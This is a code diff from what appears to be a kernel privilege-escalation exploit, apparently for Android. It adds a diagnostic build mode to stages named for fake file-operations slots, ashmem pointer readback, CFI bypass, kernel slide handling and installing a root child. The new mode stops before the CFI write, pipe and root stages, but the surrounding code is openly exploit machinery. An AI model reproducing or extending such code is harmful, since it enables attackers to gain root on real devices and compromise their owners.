@@ -240,7 +240,10 @@ static void readiness_checkpoint_preserve_errno(
 #endif
 #endif
 
-#if ((defined(RMG_DIAG_COW_ONLY) && RMG_DIAG_COW_ONLY) || \
+#if defined(RMG_DIAG_CFI_POINTER_READBACK_ONLY) && \
+    RMG_DIAG_CFI_POINTER_READBACK_ONLY
+#define PSELECT_CFI_ROUTE_ATTEMPTS 1
+#elif ((defined(RMG_DIAG_COW_ONLY) && RMG_DIAG_COW_ONLY) || \
      (defined(RMG_DIAG_PI_PROBE_ONLY) && RMG_DIAG_PI_PROBE_ONLY) || \
      (defined(RMG_DIAG_CFI_ONLY) && RMG_DIAG_CFI_ONLY) || \
      (defined(RMG_DIAG_PIPE_PHYSRW_ONLY) && \
@@ -286,7 +289,10 @@ uint64_t slide_bootid_after;
 uint64_t slide_bootid_want;
 ssize_t slide_bootid_restore_ret = -1;
 
-#if defined(RMG_DIAG_FOPS_READBACK_ONLY) && RMG_DIAG_FOPS_READBACK_ONLY
+#if (defined(RMG_DIAG_FOPS_READBACK_ONLY) && \
+     RMG_DIAG_FOPS_READBACK_ONLY) || \
+    (defined(RMG_DIAG_CFI_POINTER_READBACK_ONLY) && \
+     RMG_DIAG_CFI_POINTER_READBACK_ONLY)
 static int try_fake_fops_slots_readback(uint32_t *mismatch_mask_out,
                                        uint64_t expected_llseek);
 static int try_ashmem_fops_readback(void);
@@ -6664,7 +6670,10 @@ int install_child_root(int fd) {
 #endif
 }
 
-#if defined(RMG_DIAG_FOPS_READBACK_ONLY) && RMG_DIAG_FOPS_READBACK_ONLY
+#if (defined(RMG_DIAG_FOPS_READBACK_ONLY) && \
+     RMG_DIAG_FOPS_READBACK_ONLY) || \
+    (defined(RMG_DIAG_CFI_POINTER_READBACK_ONLY) && \
+     RMG_DIAG_CFI_POINTER_READBACK_ONLY)
 static int try_fake_fops_slots_readback(uint32_t *mismatch_mask_out,
                                         uint64_t expected_llseek) {
   static const char *const names[] = {
@@ -6795,7 +6804,21 @@ int try_cfi_stage(void) {
    * global fops pointer. The run_exploit dispatcher starts the keeper after
    * this route returns, before any top-level exit can release these mappings. */
   __atomic_store_n(&fops_backing_retention_required, 1, __ATOMIC_RELEASE);
-#if defined(RMG_DIAG_UCLAMP_TRIGGER_ONLY) && \
+#if defined(RMG_DIAG_CFI_POINTER_READBACK_ONLY) && \
+    RMG_DIAG_CFI_POINTER_READBACK_ONLY
+  int pointer_readback_ok = try_ashmem_fops_readback();
+  int pointer_readback_step = cfi_last_step;
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+  rmg_diag_checkpoint("cfi-pointer-readback-only-stop",
+                      pointer_readback_ok, pointer_readback_step);
+#endif
+  cfi_last_step = 42;
+  cfi_last_errno = 0;
+  pr_warning("CFI pointer readback diagnostic complete ok=%d step=%d; "
+             "stopping before CFI write, pipe, and root stages\n",
+             pointer_readback_ok, pointer_readback_step);
+  return 0;
+#elif defined(RMG_DIAG_UCLAMP_TRIGGER_ONLY) && \
     RMG_DIAG_UCLAMP_TRIGGER_ONLY && \
     (!defined(RMG_DIAG_CFI_ONLY) || !RMG_DIAG_CFI_ONLY) && \
     (!defined(RMG_DIAG_CFI_PHYSRW_PROOF_ONLY) || \
